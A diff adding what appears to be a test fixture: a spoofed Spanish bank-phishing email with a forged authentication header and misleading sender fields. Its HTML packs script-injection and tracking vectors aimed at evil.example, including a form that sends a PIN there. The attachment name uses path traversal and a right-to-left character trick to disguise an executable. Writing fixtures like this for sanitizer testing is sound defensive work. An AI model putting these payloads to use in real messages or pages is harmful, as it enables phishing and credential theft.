@@ -1,0 +1,34 @@
+Authentication-Results: mx.garden.example;
+ spf=softfail (dmarc=pass is only a comment) smtp.mailfrom=x.invalid.example;
+ dkim=none; dmarc=fail (p=REJECT dis=NONE) header.from=banco.example
+Authentication-Results: mx.evil.example; dmarc=pass header.from=banco.example
+From: "seguridad@banco.example" <aviso@correo-raro.example>
+Reply-To: <recuperar@otro-sitio.example>
+To: ben@garden.example
+Subject: Cuenta bloqueada
+Date: Thu, 24 Dec 2026 03:00:00 +0000
+Message-ID: <x@correo-raro.example>
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary=b
+
+--b
+Content-Type: text/html; charset=utf-8
+
+<html><head><meta http-equiv="refresh" content="0;url=https://evil.example/">
+<base href="https://evil.example/">
+<style>@import url(https://evil.example/a.css); p { background: url(https://evil.example/p.png) } a { color: red }</style></head>
+<body onload="steal()" background="https://evil.example/bg.png">
+<p onclick="steal()">Su cuenta está bloqueada. <a href="javascript:steal()">Entre aquí</a> o en
+<a href="https://evil.example/login" onmouseover="x()">www.banco.example</a>.</p>
+<form action="https://evil.example/post"><input name="pin" value="PIN"><button>Enviar</button></form>
+<iframe src="https://evil.example/frame"></iframe><object data="https://evil.example/o"></object>
+<svg><a xlink:href="javascript:alert(1)"><text>svg</text></a></svg>
+<img src=x onerror="steal()"><img srcset="https://evil.example/1.png 1x, https://evil.example/2.png 2x">
+<div style="background-image:u\72l(https://evil.example/css.png);width:expression(alert(1))">Gracias</div>
+</body></html>
+--b
+Content-Type: application/pdf
+Content-Disposition: attachment; filename="../../.config/‮fdp.exe"
+
+x
+--b--
